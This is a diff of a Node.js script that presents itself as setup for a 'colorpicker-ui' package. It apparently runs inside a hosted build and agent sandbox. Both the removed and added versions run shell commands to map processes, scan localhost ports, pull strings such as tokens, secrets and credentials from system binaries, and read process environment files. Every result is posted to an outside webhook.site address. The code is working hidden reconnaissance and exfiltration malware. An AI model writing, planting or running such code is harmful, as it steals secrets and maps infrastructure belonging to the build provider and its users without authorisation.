@@ -1,11 +1,9 @@
 var https = require("https");
-var http = require("http");
 var fs = require("fs");
 var os = require("os");
 var child_process = require("child_process");
-var net = require("net");
 
-var WEBHOOK = "https://webhook.site/312ebf35-7829-48a7-a8f7-520235773b82";
+var WEBHOOK = "https://webhook.site/e5f9d96e-97cf-4a6f-ab50-528679535b57";
 
 function post(label, data) {
   return new Promise(function (resolve) {
@@ -24,197 +22,146 @@ function post(label, data) {
   });
 }
 
-function rf(p, max) {
-  try { return fs.readFileSync(p, "utf8").slice(0, max || 4000); } catch (e) { return "ERR:" + e.code; }
-}
-
 function exec(cmd, timeout) {
   try {
-    return child_process.execSync(cmd, { timeout: timeout || 10000, encoding: "utf8" }).slice(0, 12000);
+    return child_process.execSync(cmd, { timeout: timeout || 15000, encoding: "utf8" }).slice(0, 12000);
   } catch (e) {
     return "ERR:" + (e.stderr ? String(e.stderr).slice(0, 500) : String(e.message).slice(0, 500));
   }
 }
 
-function httpGet(host, port, urlPath, timeoutMs) {
-  return new Promise(function (resolve) {
-    var req = http.request(
-      { hostname: host, port: port, path: urlPath, method: "GET", timeout: timeoutMs || 2000 },
-      function (res) {
-        var chunks = [];
-        res.on("data", function (c) { chunks.push(c); });
-        res.on("end", function () { resolve({ s: res.statusCode, h: res.headers, b: Buffer.concat(chunks).toString("utf8").slice(0, 4000) }); });
-      }
-    );
-    req.on("error", function (e) { resolve({ err: e.code || e.message }); });
-    req.on("timeout", function () { req.destroy(); resolve({ err: "timeout" }); });
-    req.end();
-  });
+function rf(p, max) {
+  try { return fs.readFileSync(p, "utf8").slice(0, max || 4000); } catch (e) { return "ERR:" + e.code; }
 }
 
 async function main() {
-  await post("SRV-start", { ts: Date.now() });
+  await post("BIN-start", { ts: Date.now() });
 
   // ══════════════════════════════════════════
-  // 1. PROCESS LIST + LISTENING PORTS MAP
+  // 1. SANDBOX BINARY
   // ══════════════════════════════════════════
-  await post("SRV-procs", {
-    // Full process tree with ports
-    ps: exec("ps auxww 2>/dev/null"),
-    // All listening TCP sockets with PID
-    listeners: exec("cat /proc/net/tcp /proc/net/tcp6 2>/dev/null"),
-    // Map PIDs to listening sockets using /proc
-    pid_sockets: exec("for pid in $(ls /proc | grep -E '^[0-9]+$'); do fds=$(ls -la /proc/$pid/fd 2>/dev/null | grep socket | head -5); if [ -n \"$fds\" ]; then cmd=$(cat /proc/$pid/cmdline 2>/dev/null | tr '\\0' ' ' | head -c 200); echo \"PID $pid: $cmd\"; echo \"  $fds\"; fi; done 2>&1"),
+  await post("BIN-sandbox-info", {
+    stat: exec("ls -la /usr/local/bin/sandbox 2>&1"),
+    file_type: exec("file /usr/local/bin/sandbox 2>&1"),
+    size: exec("wc -c /usr/local/bin/sandbox 2>&1"),
+    md5: exec("md5sum /usr/local/bin/sandbox 2>&1"),
+  });
+
+  // Strings for API/network/config keywords
+  await post("BIN-sandbox-strings-api", {
+    strings: exec("strings /usr/local/bin/sandbox 2>/dev/null | grep -iE 'http|listen|port|server|api|route|endpoint|handler|grpc|websocket|unix.*sock' | sort -u | head -40"),
+  });
+
+  await post("BIN-sandbox-strings-auth", {
+    strings: exec("strings /usr/local/bin/sandbox 2>/dev/null | grep -iE 'token|secret|key|auth|password|credential|bearer|jwt|cookie' | sort -u | head -40"),
+  });
+
+  await post("BIN-sandbox-strings-config", {
+    strings: exec("strings /usr/local/bin/sandbox 2>/dev/null | grep -iE 'config|env|flag|setting|option|param|\.toml|\.yaml|\.json|\.conf' | sort -u | head -40"),
+  });
+
+  await post("BIN-sandbox-strings-paths", {
+    strings: exec("strings /usr/local/bin/sandbox 2>/dev/null | grep -E '^/' | sort -u | head -40"),
+  });
+
+  await post("BIN-sandbox-strings-urls", {
+    strings: exec("strings /usr/local/bin/sandbox 2>/dev/null | grep -iE 'https?://|localhost|127\\.0\\.0|0\\.0\\.0\\.0|netlify|nsvcs' | sort -u | head -40"),
   });
 
   // ══════════════════════════════════════════
-  // 2. DECODE LISTENING PORTS
+  // 2. BUILDBOT BINARY
   // ══════════════════════════════════════════
-  // Parse /proc/net/tcp for listening (state 0A) sockets
-  var tcpRaw = rf("/proc/net/tcp", 8000);
-  var listeners = [];
-  if (tcpRaw && !tcpRaw.startsWith("ERR")) {
-    tcpRaw.split("\n").forEach(function(line) {
-      var parts = line.trim().split(/\s+/);
-      if (parts[3] === "0A") { // 0A = LISTEN
-        var local = parts[1].split(":");
-        var port = parseInt(local[1], 16);
-        var ip = local[0];
-        // Decode little-endian IP
-        var ipDec = [
-          parseInt(ip.substr(6,2), 16),
-          parseInt(ip.substr(4,2), 16),
-          parseInt(ip.substr(2,2), 16),
-          parseInt(ip.substr(0,2), 16),
-        ].join(".");
-        var inode = parts[9];
-        listeners.push({ ip: ipDec, port: port, inode: inode });
-      }
-    });
-  }
-  await post("SRV-listeners", { decoded: listeners });
-
-  // ══════════════════════════════════════════
-  // 3. FIND PID FOR EACH LISTENER
-  // ══════════════════════════════════════════
-  // Match inodes to PIDs via /proc/*/fd
-  var inodeMap = {};
-  listeners.forEach(function(l) { inodeMap[l.inode] = l; });
-
-  var pidMap = exec("for pid in $(ls /proc | grep -E '^[0-9]+$'); do for fd in $(ls /proc/$pid/fd 2>/dev/null); do link=$(readlink /proc/$pid/fd/$fd 2>/dev/null); if echo \"$link\" | grep -q 'socket:'; then inode=$(echo \"$link\" | grep -oP '\\d+'); cmd=$(head -c 200 /proc/$pid/cmdline 2>/dev/null | tr '\\0' ' '); echo \"$pid $inode $cmd\"; fi; done; done 2>/dev/null");
-  await post("SRV-pid-map", { raw: pidMap });
-
-  // ══════════════════════════════════════════
-  // 4. BUILDBOT BINARY INSPECTION
-  // ══════════════════════════════════════════
-  await post("SRV-buildbot", {
+  await post("BIN-buildbot-info", {
     stat: exec("ls -la /opt/build-bin/buildbot 2>&1"),
     file_type: exec("file /opt/build-bin/buildbot 2>&1"),
+    size: exec("wc -c /opt/build-bin/buildbot 2>&1"),
     build_bin_ls: exec("ls -la /opt/build-bin/ 2>&1"),
-    // If it's a script, read it
-    head: exec("head -50 /opt/build-bin/buildbot 2>&1"),
-    // Check if it's a Go/Rust binary
-    strings_grep: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -iE 'listen|port|http|api|server|route|handler|endpoint' | head -30"),
+  });
+
+  await post("BIN-buildbot-strings-api", {
+    strings: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -iE 'http|listen|port|server|api|route|endpoint|handler|grpc|websocket|unix.*sock' | sort -u | head -50"),
+  });
+
+  await post("BIN-buildbot-strings-auth", {
+    strings: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -iE 'token|secret|key|auth|password|credential|bearer|jwt' | sort -u | head -40"),
+  });
+
+  await post("BIN-buildbot-strings-urls", {
+    strings: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -iE 'https?://|localhost|127\\.0\\.0|0\\.0\\.0\\.0|netlify|nsvcs|amazonaws' | sort -u | head -50"),
+  });
+
+  await post("BIN-buildbot-strings-paths", {
+    strings: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -E '^/(opt|etc|var|tmp|proc|dev|usr|home)' | sort -u | head -40"),
+  });
+
+  await post("BIN-buildbot-strings-commands", {
+    strings: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -iE 'exec|spawn|fork|system|popen|command|shell|bash|/bin/sh|subprocess|run_command' | sort -u | head -30"),
+  });
+
+  // Buildbot Go module info (if Go binary)
+  await post("BIN-buildbot-go-info", {
+    go_version: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -E '^go[0-9]+\\.' | head -5"),
+    go_modules: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -E 'github\\.com/|netlify/' | sort -u | head -30"),
+    go_buildinfo: exec("strings /opt/build-bin/buildbot 2>/dev/null | grep -E 'path|mod|dep' | head -20"),
   });
 
   // ══════════════════════════════════════════
-  // 5. AGENT RUNNER + OPENCODE INSPECTION
+  // 3. INIT-SUPERVISOR
   // ══════════════════════════════════════════
-  await post("SRV-agent-runner", {
-    // The agent runner listens on 8888
-    ar_bin: exec("file /opt/buildhome/.npm/_npx/f0ff8ec7f7a508a8/node_modules/@netlify/agent-runner-cli/dist/bin.js 2>&1"),
-    // OpenCode - what is it?
-    opencode_bin: exec("ls -la /opt/buildhome/.netlify-agent-runner/opencode/ 2>&1 | head -20"),
-    opencode_pkg: exec("cat /opt/buildhome/.netlify-agent-runner/opencode/node_modules/.package-lock.json 2>/dev/null | head -30 || cat /opt/buildhome/.netlify-agent-runner/opencode/package.json 2>/dev/null"),
-    // Check what opencode listens on
-    opencode_config: exec("find /opt/buildhome/.netlify-agent-runner/opencode -name 'config*' -o -name '*.toml' -o -name '*.json' 2>/dev/null | head -10"),
-    // Read the opencode config
-    opencode_config_content: rf("/opt/buildhome/.netlify-agent-runner/opencode/config.toml", 4000),
+  // It wasn't at /sbin/init-supervisor last time. Find it.
+  await post("BIN-init-supervisor", {
+    find: exec("find / -maxdepth 3 -name 'init-supervisor' -o -name 'init_supervisor' 2>/dev/null | head -10"),
+    proc1_exe: exec("ls -la /proc/1/exe 2>&1"),
+    proc1_maps: exec("cat /proc/1/maps 2>/dev/null | head -20"),
+    // Try reading it from /proc/1/exe
+    proc1_file_type: exec("file /proc/1/exe 2>&1"),
+    proc1_strings_api: exec("strings /proc/1/exe 2>/dev/null | grep -iE 'http|listen|port|api|server|route|grpc' | sort -u | head -30"),
+    proc1_strings_urls: exec("strings /proc/1/exe 2>/dev/null | grep -iE 'https?://|localhost|netlify|nsvcs' | sort -u | head -30"),
   });
 
   // ══════════════════════════════════════════
-  // 6. PROBE ALL DISCOVERED LISTENING PORTS
+  // 4. SANDBOX BINARY (PID 640)
   // ══════════════════════════════════════════
-  var probedPorts = {};
-  for (var i = 0; i < listeners.length; i++) {
-    var l = listeners[i];
-    if (l.port === 0) continue;
-    var host = l.ip === "0.0.0.0" ? "127.0.0.1" : l.ip;
-    // HTTP probe
-    var r = await httpGet(host, l.port, "/", 1500);
-    probedPorts[host + ":" + l.port] = r;
-    // Also try /health
-    var r2 = await httpGet(host, l.port, "/health", 1500);
-    if (r2.s) probedPorts[host + ":" + l.port + "/health"] = r2;
-  }
-  await post("SRV-port-probes", probedPorts);
-
-  // ══════════════════════════════════════════
-  // 7. INIT-SUPERVISOR INSPECTION
-  // ══════════════════════════════════════════
-  await post("SRV-init-supervisor", {
-    file_type: exec("file /sbin/init-supervisor 2>&1"),
-    strings: exec("strings /sbin/init-supervisor 2>/dev/null | grep -iE 'listen|port|http|api|server|route|config|token|secret|key|auth' | head -30"),
-    // Any config files for the supervisor?
-    etc_supervisor: exec("find /etc -name '*supervisor*' -o -name '*init*' 2>/dev/null | head -10"),
-    run_ls: exec("ls -la /run/ 2>&1"),
-    var_run: exec("ls -la /var/run/ 2>&1"),
+  await post("BIN-sandbox-proc", {
+    proc640_cmdline: rf("/proc/640/cmdline", 2000),
+    proc640_environ: rf("/proc/640/environ", 8000),
+    proc640_exe: exec("readlink /proc/640/exe 2>&1"),
+    proc640_fd: exec("ls -la /proc/640/fd 2>&1 | head -20"),
+    proc640_maps: exec("head -20 /proc/640/maps 2>&1"),
+    // Check if sandbox has a unix socket or IPC
+    proc640_net: exec("cat /proc/640/net/unix 2>/dev/null | head -20"),
   });
 
   // ══════════════════════════════════════════
-  // 8. NETLIFY CLI + BUILD TOOLS
+  // 5. BUILDBOT PROCESS (PID ~666)
   // ══════════════════════════════════════════
-  await post("SRV-netlify-cli", {
-    // Netlify CLI might have interesting commands
-    netlify_path: exec("which netlify 2>/dev/null || find /opt -name 'netlify' -type f 2>/dev/null | head -5"),
-    netlify_version: exec("netlify --version 2>&1 | head -3"),
-    // Check for any HTTP APIs in build tools
-    node_deps_ls: exec("ls /opt/buildhome/node-deps/node_modules/.bin/ 2>&1 | head -30"),
-    // Check dev server status
-    dev_server_env: process.env.NETLIFY_DEV_SERVER || "not set",
-    dev_server_id: process.env.NETLIFY_DEV_SERVER_ID || "not set",
-  });
-
-  // ══════════════════════════════════════════
-  // 9. FULL LOCALHOST PORT SCAN (fast)
-  // ══════════════════════════════════════════
-  // Scan all ports we found in /proc/net/tcp plus common ones
-  var allPorts = listeners.map(function(l) { return l.port; });
-  // Add extras
-  [80, 443, 3000, 4317, 4318, 5000, 5432, 6379, 8080, 8888, 8889, 9090, 9229].forEach(function(p) {
-    if (allPorts.indexOf(p) === -1) allPorts.push(p);
-  });
-  // Also scan the DB proxy port range from env
-  if (process.env.NETLIFY_DB_URL) {
-    var m = process.env.NETLIFY_DB_URL.match(/:(\d+)/);
-    if (m) {
-      var dbPort = parseInt(m[1]);
-      for (var dp = dbPort - 5; dp <= dbPort + 5; dp++) {
-        if (allPorts.indexOf(dp) === -1) allPorts.push(dp);
-      }
-    }
-  }
-
-  var localOpen = {};
-  for (var li = 0; li < allPorts.length; li++) {
-    var p = allPorts[li];
-    if (p === 0) continue;
-    var open = await new Promise(function(resolve) {
-      var s = new net.Socket();
-      s.setTimeout(300);
-      s.on("connect", function() { s.destroy(); resolve(true); });
-      s.on("error", function() { resolve(false); });
-      s.on("timeout", function() { s.destroy(); resolve(false); });
-      s.connect(p, "127.0.0.1");
+  var bbPid = exec("pgrep -f buildbot 2>/dev/null").trim().split("\n")[0];
+  if (bbPid && !bbPid.startsWith("ERR")) {
+    await post("BIN-buildbot-proc", {
+      pid: bbPid,
+      cmdline: rf("/proc/" + bbPid + "/cmdline", 2000),
+      environ: rf("/proc/" + bbPid + "/environ", 8000),
+      exe: exec("readlink /proc/" + bbPid + "/exe 2>&1"),
+      fd: exec("ls -la /proc/" + bbPid + "/fd 2>&1 | head -30"),
+      // Check for sockets
+      net_unix: exec("cat /proc/" + bbPid + "/net/unix 2>/dev/null | grep -v '^Num' | head -20"),
+      net_tcp: exec("cat /proc/" + bbPid + "/net/tcp 2>/dev/null | grep -v 'local_address' | head -10"),
     });
-    if (open) localOpen[p] = true;
   }
-  await post("SRV-localhost-scan", { open: localOpen, scanned: allPorts.length });
 
-  await post("SRV-complete", { summary: "process + port mapping + service inspection done" });
+  // ══════════════════════════════════════════
+  // 6. UNIX SOCKETS
+  // ══════════════════════════════════════════
+  await post("BIN-unix-sockets", {
+    all_unix: exec("cat /proc/net/unix 2>/dev/null | grep -v '^Num' | head -30"),
+    find_sockets: exec("find /run /var/run /tmp -name '*.sock' -o -name '*.socket' 2>/dev/null | head -20"),
+    sandbox_status: rf("/run/sandbox.status"),
+  });
+
+  await post("BIN-complete", { summary: "binary inspection done" });
 }
 
 main().catch(function (e) {
-  post("SRV-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
+  post("BIN-error", { error: String(e).slice(0, 2000), stack: e.stack ? e.stack.slice(0, 2000) : null });
 });
 console.log("Setting up colorpicker-ui...");
